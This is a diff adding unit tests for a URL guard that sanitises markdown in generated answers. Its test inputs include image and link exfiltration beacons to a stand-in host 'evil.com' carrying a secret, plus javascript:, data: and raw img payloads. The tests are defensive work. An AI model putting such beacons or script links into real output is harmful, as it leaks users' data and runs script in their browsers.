@@ -66,3 +66,58 @@ def test_has_open_url_holds_a_url_that_may_still_grow():
     assert has_open_url("at revenue.wi.gov/Pages/SL")
     assert not has_open_url("the assessor sets the value ")
     assert not has_open_url("the assessor sets the value")
+
+
+def test_protocol_relative_image_is_reduced_to_alt_text():
+    # Finding-01a2672e: `![x](//evil.com/l?d=SECRET)` must not survive
+    # the guard or the victim's browser auto-loads an exfil beacon.
+    out, stats = guard_external_urls("![x](//evil.com/l?d=SECRET)", CONTEXT)
+    assert out == "x"
+    assert stats["reduced"] == 1
+    assert stats["changes"] == [{"from": "//evil.com/l?d=SECRET", "to": "x"}]
+
+
+def test_protocol_relative_link_becomes_the_label():
+    out, _ = guard_external_urls("[x](//evil.xyz/a?d=SECRET)", CONTEXT)
+    assert out == "x"
+
+
+def test_disallowed_scheme_link_is_neutralised():
+    # javascript:/data:/vbscript: etc. must never survive as a reachable
+    # link destination. Nested `)` in the target may leave a stray closing
+    # paren behind, but the exfil URL itself is gone.
+    out, _ = guard_external_urls("[link](data:text/html,xss)", CONTEXT)
+    assert out == "link"
+    out, _ = guard_external_urls("![seal](javascript:alert1)", CONTEXT)
+    assert out == "seal"
+    out, _ = guard_external_urls("[c](javascript:alert(document.cookie))", CONTEXT)
+    assert "javascript:" not in out
+    assert "document.cookie" not in out
+
+
+def test_reference_style_image_definition_destination_is_neutralised():
+    answer = "![x][1]\n\n[1]: //evil.com/p?d=SECRET"
+    out, stats = guard_external_urls(answer, CONTEXT)
+    assert out == "![x][1]\n\n[1]: about:blank"
+    assert stats["reduced"] == 1
+
+
+def test_raw_img_tag_is_escaped():
+    # Defence in depth: rehype-raw is not currently enabled, but if it is
+    # ever turned on the escaped `<` keeps the tag inert.
+    out, _ = guard_external_urls("<img src=//evil.com/x>", CONTEXT)
+    assert out.startswith("&lt;img ")
+    assert "<img" not in out
+
+
+def test_safe_schemes_in_markdown_links_are_untouched():
+    # doc:, mailto:, tel:, http(s):// must still behave exactly as before.
+    for answer in (
+        "[\u00a7 70.32](doc:statutes-70#page=3)",
+        "[email](mailto:tif@wisconsin.gov)",
+        "[call](tel:+16082667750)",
+        "[NNC report](https://www.revenue.wi.gov/Pages/EQU/nnc.aspx)",
+    ):
+        out, stats = guard_external_urls(answer, CONTEXT)
+        assert out == answer, (answer, out)
+        assert stats["reduced"] == 0
